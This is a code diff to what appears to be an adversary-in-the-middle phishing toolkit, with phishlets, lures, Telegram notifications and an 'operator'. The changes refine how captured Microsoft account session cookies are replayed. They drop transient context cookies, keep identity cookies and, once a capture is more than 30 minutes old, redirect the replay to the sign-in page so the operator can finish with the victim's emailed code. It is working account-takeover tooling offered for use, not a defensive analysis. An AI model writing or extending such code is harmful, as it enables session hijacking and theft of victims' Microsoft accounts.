@@ -20,6 +20,13 @@ const { openDb } = require('./db');
 const { PhishletLoader, loadFile } = require('./phishlets/loader');
 const { sendTelegram } = require('./notify');
 
+// How old a consumer capture may be before a replay stops trusting its MSA
+// session. Fresh captures silent-auth straight into the app; stale ones make AAD
+// render the account picker, whose tile POST is the one that dies with
+// "contextID ... matching cookie". Past this age the replay is pointed at the
+// sign-in landing instead, so the operator finishes with the emailed code.
+const STALE_REPLAY_MS = 30 * 60 * 1000;
+
 // Generic Cloudflare API call, used only for gateway DNS. Throws on any non-2xx
 // so the caller can surface the reason (a 403 means the token lacks the scope).
 function cfApi(token, method, path, body) {
@@ -821,6 +828,7 @@ class Engine extends EventEmitter {
       ...c,
       domain: /^__Host-/.test(c.name) ? '' : (this.baseDomain || c.domain)
     }));
+    let staleMsa = false;
     // A capture taken through the Copilot/Outlook-home-page (OHP) flow carries
     // `Cascade.*`, `Ohp*`, `ASLBSA*`, `CAS_PROGRAM`, `SSRUserType`, `OH.RNG`,
     // `CS` and per-request `.AspNetCore.*` nonce/correlation cookies. Those steer
@@ -840,6 +848,28 @@ class Engine extends EventEmitter {
     if (String(session.phishlet).startsWith('microsoft') && cookies.some((c) => /^ESTSAUTH/.test(c.name))) {
       const msa = /^(MSP|PPLState$|JSHP?$|ANON$|WLSSC$|NAP$|MSCC$|OParams|SDIDC$|__Host-MSAAUTHP$|Cascade\.)/;
       for (let i = cookies.length - 1; i >= 0; i--) if (msa.test(cookies[i].name)) cookies.splice(i, 1);
+    }
+    // Consumer (MSA) replay: drop the TRANSIENT context cookies and keep the
+    // identity ones. `NAP`/`ANON`/`esctx*`/`fpc` belong to the *authorize context
+    // that captured them*; replayed hours later AAD still sees them, skips minting
+    // a new context, shows the account picker and then answers "contextID ... did
+    // not have a matching cookie" because the replayed `NAP` no longer matches.
+    // Keeping `__Host-MSAAUTHP`/`MSPCID`/`MUID` means the account is still known,
+    // so the picker renders and the context is minted fresh for THIS run.
+    if (String(session.phishlet).startsWith('microsoft') && !cookies.some((c) => /^ESTSAUTH/.test(c.name))) {
+      const transient = /^(NAP|ANON|MSPAuth|MSPProf|MSPPre|MSPRequ|MSPOK|fpc|x-ms-gateway-slice|stsservicecookie)$|^esctx/;
+      for (let i = cookies.length - 1; i >= 0; i--) if (transient.test(cookies[i].name)) cookies.splice(i, 1);
+      // A stale MSA session still makes AAD render the account picker (whose POST
+      // is what fails), so past STALE_MS drop the session too: AAD then serves the
+      // identifier page and the operator finishes with the emailed code instead of
+      // a dead picker. A fresh capture keeps it and silent-auths.
+      const age = Date.now() - Number(latest.at || 0);
+      if (age > STALE_REPLAY_MS) {
+        staleMsa = true;
+        for (let i = cookies.length - 1; i >= 0; i--) {
+          if (/^__Host-MSAAUTH/.test(cookies[i].name)) cookies.splice(i, 1);
+        }
+      }
     }
     // The modern OWA app picks its auth path from the presence of two cookies:
     // with `OIDC`/`OWAAppIdType` it runs the OIDC/common silent flow (which works
@@ -868,8 +898,16 @@ class Engine extends EventEmitter {
     // drags the whole M365 portal -> m365 -> Copilot chain, whose client MSAL
     // bootstrap re-auths in a loop, while an app happy with the SSO cookie
     // settles at once.
-    const target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
-    const targetUrl = `https://${target.host}${port}${target.path}${target.path.includes('?') ? '&' : '?'}l=${lure}`;
+    let target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
+    if (staleMsa) {
+      // Stale consumer jar: start on the sign-in landing (identifier prefilled)
+      // instead of the app, so the flow never reaches the broken picker.
+      const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === session.phishlet);
+      const landing = compiled && compiled.hosts && compiled.hosts[0] && compiled.hosts[0].landing;
+      if (landing) target = { host: primary, path: landing };
+    }
+    let targetUrl = `https://${target.host}${port}${target.path}${target.path.includes('?') ? '&' : '?'}l=${lure}`;
+    // NB: no login_hint here. MSA validates redirect_uri strictly once the hint is\n    // present and answers 'redirect_uri is not valid' for the app origin.\n
     // Bind the replay browser to THIS session. The URL injector does this for
     // pasted links, but the isolated browser plants the jar directly and used to
     // arrive without a sid - so every replay opened a brand-new creds-less row
